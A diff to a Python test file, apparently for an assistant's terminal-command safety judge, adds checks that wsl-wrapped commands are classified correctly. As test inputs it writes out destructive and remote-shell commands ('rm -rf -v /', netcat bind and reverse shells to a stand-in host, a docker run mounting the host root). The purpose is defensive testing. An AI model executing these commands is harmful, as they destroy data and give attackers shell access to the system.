@@ -159,5 +159,13 @@ for c in ("en", *(ONLY or tongue.ALL)):
     for what in ("Block Tom", "Press OK: Block Tom?", 'Press "Blockieren" on each of these 12', 'Press "Ja" for each of these 12'):
         q = tongue.say(app.Session.question(Fake(terppilot=None), what, "", {}))
         check(f"{c}: a yes to {q!r} does not count", words.puts(q, what)); check(f"{c}: {q!r} is English", c == "en" or "hould I" not in q and "It says" not in q)
+# ---- 8. wsl inner command flags must not trigger wsl list/version FINE or drop command name --------------------------------------------------------
+_root = str(Path(__file__).resolve().parents[1])
+if _root not in sys.path: sys.path.append(_root)
+from addons.terminal import judge as _tjudge
+for _cmd, _want in (("wsl rm -rf -v /", _tjudge.NEVER), ("wsl -d Ubuntu -e rm -rf -v /", _tjudge.NEVER), ("wsl nc -l -e /bin/sh", _tjudge.NEVER), ("wsl nc -e /bin/sh host.example 4444", _tjudge.NEVER), ("wsl docker run -v /:/host alpine", _tjudge.DANGEROUS), ("wsl -l -v", _tjudge.FINE)):
+    _v = _tjudge.judge(_cmd, "powershell")
+    check(f"wsl judge classifies {_cmd!r}", _v.level == _want, (_v.level, _v.does))
+
 tongue.use("en")
 print(f"{good}/{good + len(bad)}", flush=True); sys.exit(bool(bad))
